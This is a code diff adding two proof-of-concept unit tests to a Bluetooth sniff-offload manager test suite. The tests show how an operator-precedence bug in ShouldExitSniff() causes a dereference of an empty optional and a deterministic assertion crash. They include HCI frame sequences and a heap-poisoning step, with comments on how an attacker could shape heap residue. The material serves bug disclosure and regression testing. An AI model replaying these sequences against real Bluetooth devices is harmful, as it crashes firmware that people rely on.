@@ -355,6 +355,113 @@ TEST_F(SniffOffloadManagerTest, CreationAndDestructionAllConnectionsClosed) {
   EXPECT_TRUE(NoErrors());
 }
 
+// ============================================================================
+// POC: ShouldExitSniff operator-precedence bug (CWE-783)
+//
+// In ShouldExitSniff() the expression
+//   should_control() && (dir == kHostToController) ? tx : rx
+// parses as
+//   (should_control() && (dir == kHostToController)) ? tx : rx
+// because && binds tighter than ?:. So whenever should_control() is false the
+// ternary unconditionally evaluates parameters_->allow_exit_sniff_on_rx.
+// ============================================================================
+
+// Primary variant (controller-only frames, no host commands).
+//
+// parameters_ is a disengaged std::optional. should_control() is false because
+// connection_state() == kPendingParameters. The precedence bug forces a
+// dereference of the disengaged optional. This is undefined behaviour: under a
+// hardened libc++ it aborts immediately; otherwise it reads heap residue and,
+// when that residue is non-zero, drives a PW_CHECK(false) crash inside
+// SendExitSniffMode().
+//
+// The ConnectionFsm node is heap-allocated by DynamicMap::try_emplace via the
+// manager's allocator. To model an MCU allocator that does not zero fresh
+// blocks, we pre-fill the allocator's entire arena with 0xFF before the
+// manager is constructed.
+TEST_F(SniffOffloadManagerTest, PocShouldExitSniffDisengagedOptional) {
+  // Force manager construction so any up-front allocations (e.g. DynamicMap
+  // bookkeeping) land first, then poison every remaining free byte in the
+  // arena. On a real device this residue is whatever was previously on the
+  // heap; an attacker can influence it via earlier traffic or retry until it
+  // is non-zero.
+  (void)sniff_offload_manager();
+  {
+    std::array<void*, 64> held{};
+    size_t n = 0;
+    for (size_t sz = 768; sz >= 8; sz /= 2) {
+      while (n < held.size()) {
+        void* p = allocator().Allocate(pw::allocator::Layout(sz, 1));
+        if (p == nullptr) {
+          break;
+        }
+        std::memset(p, 0xFF, sz);
+        held[n++] = p;
+      }
+    }
+    for (size_t i = 0; i < n; ++i) {
+      allocator().Deallocate(held[i]);
+    }
+  }  // Arena now contains 0xFF residue.
+
+  // (1) Controller -> host: HCI_Connection_Complete. Allocates a fresh
+  //     ConnectionFsm with parameters_ == std::nullopt and enabled_ == false.
+  EXPECT_EQ(Simulate(ConnectionComplete(kConnectionHandle)),
+            kPassthroughResume);
+
+  // (2) Controller -> host: HCI_Mode_Change{SNIFF}. Sets connection_mode_ to
+  //     kSniff with no guard on parameters_.
+  EXPECT_EQ(Simulate(ModeChangeEvent(kConnectionHandle,
+                                     emboss::AclConnectionMode::SNIFF)),
+            kPassthroughResume);
+
+  // (3) Controller -> host: one ACL data frame. Routes to
+  //     HandleInput(AclActivity) -> ShouldExitSniff(kRx) which dereferences
+  //     the disengaged parameters_ optional. UB.
+  SimulateAclActivity(kConnectionHandle, SniffOffloadManager::Direction::kRx);
+
+  // Not reached when residue is non-zero (-> SendExitSniffMode ->
+  // PW_CHECK(false)) or under hardened libc++.
+  EXPECT_TRUE(packets_to_controller().empty());
+}
+
+// Secondary variant (deterministic crash; host enables, sets parameters, then
+// disables offload before the controller drives the link into sniff mode).
+//
+// parameters_ is engaged with allow_exit_sniff_on_rx = true and
+// sniff_max_interval != 0, so connection_state() == kControlStarted, but
+// enabled_ == false so should_control() == false. The precedence bug makes
+// ShouldExitSniff(kRx) return true regardless, and SendExitSniffMode() then
+// hits PW_CHECK(should_control() || connection_state() == kPushActive) which
+// is PW_CHECK(false). Deterministic crash, every run.
+TEST_F(SniffOffloadManagerTest, PocShouldExitSniffPrecedenceCrash) {
+  // Host setup: enable -> connect -> parameters -> disable. This is a
+  // perfectly legal API sequence that leaves the FSM with parameters_ engaged
+  // but enabled_ == false.
+  EXPECT_EQ(Simulate(WriteSniffOffloadEnable(true)), kInterceptResume);
+  EXPECT_EQ(Simulate(ConnectionComplete(kConnectionHandle)),
+            kPassthroughResume);
+  EXPECT_EQ(Simulate(WriteSniffOffloadParameters(kConnectionHandle)),
+            kInterceptResume);
+  EXPECT_EQ(Simulate(WriteSniffOffloadEnable(false)), kInterceptResume);
+  packets_to_controller().clear();
+  packets_to_host().clear();
+
+  // (1) Controller: HCI_Mode_Change{SNIFF}. connection_mode_ -> kSniff.
+  EXPECT_EQ(Simulate(ModeChangeEvent(kConnectionHandle,
+                                     emboss::AclConnectionMode::SNIFF)),
+            kPassthroughResume);
+
+  // (2) Controller: one ACL data frame -> ShouldExitSniff(kRx) returns
+  //     parameters_->allow_exit_sniff_on_rx == true despite
+  //     should_control() == false -> SendExitSniffMode() ->
+  //     PW_CHECK(false || kControlStarted == kPushActive) -> crash.
+  SimulateAclActivity(kConnectionHandle, SniffOffloadManager::Direction::kRx);
+
+  // Not reached.
+  EXPECT_TRUE(packets_to_controller().empty());
+}
+
 TEST_F(SniffOffloadManagerTest, EnableSniffBeforeConnection) {
   EXPECT_EQ(Simulate(WriteSniffOffloadEnable(true)), kInterceptResume);
   EXPECT_TRUE(CheckCommandCompleteEventSent(
